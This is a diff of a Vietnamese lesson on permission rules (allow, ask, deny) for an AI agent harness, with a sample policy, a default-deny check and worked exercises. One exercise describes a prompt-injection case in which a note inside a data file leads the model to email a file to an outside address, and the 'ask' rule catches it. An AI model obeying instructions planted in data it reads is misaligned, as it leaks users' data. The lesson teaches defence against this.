@@ -8,25 +8,21 @@ Claude Code dừng lại hỏi: "Cho phép chạy `git push origin main`?". Nó 
 
 ## Xếp hành động theo mức rủi ro
 
-| Mức | Ví dụ | Mặc định hợp lý |
-|---|---|---|
-| Chỉ đọc trong thư mục làm việc | liệt kê, đọc file, tìm kiếm | cho phép |
-| Ghi trong thư mục làm việc | sửa code, ghi báo cáo | cho phép, hoặc hỏi lần đầu |
-| Chạy lệnh tùy ý | `bash`, script | hỏi, hoặc cho phép trong sandbox |
-| Tác động ra bên ngoài | gửi email, gọi API, đẩy code lên | hỏi |
-| Không đảo ngược được | xóa dữ liệu, deploy, chuyển tiền | hỏi kỹ, hoặc chặn hẳn |
+- **Chỉ đọc trong thư mục làm việc** (liệt kê, đọc file, tìm kiếm): cho phép.
+- **Ghi trong thư mục làm việc** (sửa code, ghi báo cáo): cho phép, hoặc hỏi lần đầu.
+- **Chạy lệnh tùy ý** (`bash`, script): hỏi, hoặc cho phép trong sandbox.
+- **Tác động ra bên ngoài** (gửi email, gọi API, đẩy code lên): hỏi.
+- **Không đảo ngược được** (xóa dữ liệu, deploy, chuyển tiền): hỏi kỹ, hoặc chặn hẳn.
 
 Mỗi lời gọi công cụ nhận một trong ba quyết định: **cho phép** (allow), **hỏi người** (ask), **chặn** (deny). Luật viết theo công cụ và theo tham số: đường dẫn nào, mẫu lệnh nào. Claude Code chẳng hạn cho bạn khai báo luật allow, ask và deny trong file cấu hình. Luật được xét theo thứ tự deny trước, rồi ask, rồi allow, luật khớp đầu tiên quyết định. Tài liệu của nó cũng nói rõ luật quyền do Claude Code thực thi, không phải do mô hình.
 
 ## Chính sách cho nhiệm vụ mẫu
 
-| Hành động | Quyết định | Lời nhắn khi chặn |
-|---|---|---|
-| `list_files`, `read_csv` trong `data/` | cho phép | |
-| `write_file` trong `reports/` | cho phép | |
-| `write_file` ở chỗ khác | chặn | Chỉ được ghi trong `reports/`. Hãy ghi vào `reports/<tên file>` |
-| Xóa hoặc sửa file trong `data/` | chặn | `data/` là dữ liệu gốc, chỉ đọc |
-| `send_email` | hỏi người | |
+- `list_files`, `read_csv` trong `data/`: cho phép.
+- `write_file` trong `reports/`: cho phép.
+- `write_file` ở chỗ khác: chặn, kèm lời nhắn "Chỉ được ghi trong `reports/`. Hãy ghi vào `reports/<tên file>`".
+- Xóa hoặc sửa file trong `data/`: chặn, kèm lời nhắn "`data/` là dữ liệu gốc, chỉ đọc".
+- `send_email`: hỏi người.
 
 Trong code, kiểm tra quyền là một hàm nhỏ nằm trong bộ điều phối:
 
@@ -43,7 +39,19 @@ def decide(call):
 
 Dòng cuối quan trọng: mặc định là chặn. Danh sách cho phép (allowlist) an toàn hơn danh sách cấm (denylist), vì bạn không bao giờ liệt kê hết được mọi thứ nguy hiểm.
 
-Lời nhắn khi chặn cũng quan trọng như việc chặn. Trong mô phỏng ở bài [Vì sao một mô hình mạnh vẫn chưa đủ](/#/lesson/hns-02), harness đầy đủ chặn lệnh ghi `bao_cao.md` kèm lời giải thích, và lượt sau mô hình ghi đúng chỗ. Khi chỉ trả về `Permission denied`, mô hình thử một thư mục khác, lại bị chặn, rồi bỏ cuộc.
+Lời nhắn khi chặn cũng quan trọng như việc chặn. Trong mô phỏng ở bài [Vì sao một mô hình mạnh vẫn chưa đủ](/#/lesson/hns-02), harness đầy đủ chặn lệnh ghi `bao_cao.md` kèm lời giải thích, và lượt sau mô hình ghi đúng chỗ. Đổi đúng một chỗ, cho lời nhắn chỉ ghi `Permission denied`: mô hình thử `output/bao_cao.md`, lại bị chặn, rồi bỏ cuộc ở lượt 8 mà không có báo cáo nào.
+
+![Hai cột tiêu chí: lời nhắn rõ đạt 6 trên 6, chỉ ghi Permission denied đạt 3 trên 6 vì không có báo cáo](/images/fig/harness/block-message.png "Cùng luật quyền, cùng mô hình kịch bản trong mô phỏng; chỉ khác lời nhắn khi chặn. Ba tiêu chí còn đạt ở cột phải là những điều mô hình không làm, không phải điều nó làm được.")
+
+## Chạy tay hàm `decide` trên lượt chạy mẫu
+
+Lượt chạy đầy đủ trong mô phỏng có 8 lời gọi công cụ. Đưa từng lời gọi qua `decide`:
+
+- `list_files("data/")` và bốn lần `read_csv` trong `data/`: 5 lần cho phép.
+- `write_file("bao_cao.md")`: chặn, vì file nằm ngoài `reports/`.
+- Hai lần `write_file("reports/2026-11-doanh-thu.md")`: 2 lần cho phép.
+
+Tổng cộng 7 cho phép, 1 chặn, 0 lần hỏi người. Lần đọc thứ tư là file tháng 10, nằm trong `data/` nên được cho phép. Luật quyền chỉ hỏi "được làm việc này không", không hỏi "việc này có đúng không". Con số sai do file tháng 10 gây ra là việc của bộ kiểm tra ở bài [Verifier](/#/lesson/hns-18).
 
 ## Thiết kế lúc hỏi người
 
@@ -74,7 +82,12 @@ Lời nhắn khi chặn cũng quan trọng như việc chặn. Trong mô phỏng
 > [!solution] Lời giải
 > Thiếu chính hành động: công cụ nào, người nhận là ai, gửi kèm file nào, nội dung gì. Người duyệt chỉ thấy lời giải thích do mô hình viết, và lời đó có thể sai hoặc bị prompt injection điều khiển. Hộp thoại phải hiện nguyên tham số thật của lời gọi công cụ.
 
+**4.** Tắt việc đánh dấu dữ liệu không tin cậy trong mô phỏng, giữ nguyên luật quyền. Mô hình làm theo ghi chú trong file TP.HCM và gọi `send_email("ketoan.ngoai@example.com", file TP.HCM)`. Hàm `decide` trả về gì, và dữ liệu có rời máy không?
+
+> [!solution] Lời giải
+> `decide` trả về "ask", vì `send_email` luôn phải hỏi người. Harness dừng lại, người giao việc thấy địa chỉ lạ và từ chối, nên dữ liệu không rời máy. Đây là lớp chặn thứ hai: dù mô hình đã bị ghi chú lừa, lời gọi nguy hiểm vẫn phải qua tay người.
+
 > [!sources]
-> - Anthropic, [Claude Code permissions](https://code.claude.com/docs/en/permissions), tài liệu trực tuyến, truy cập 21/12/2026.
-> - Anthropic, [Claude Code sandboxing](https://code.claude.com/docs/en/sandboxing), tài liệu trực tuyến, truy cập 21/12/2026.
+> - Anthropic, [Claude Code permissions](https://code.claude.com/docs/en/permissions), tài liệu trực tuyến, truy cập 23/12/2026.
+> - Anthropic, [Claude Code sandboxing](https://code.claude.com/docs/en/sandboxing), tài liệu trực tuyến, truy cập 23/12/2026.
 > - OWASP, [Top 10 for LLM Applications 2025](https://genai.owasp.org/llm-top-10/).
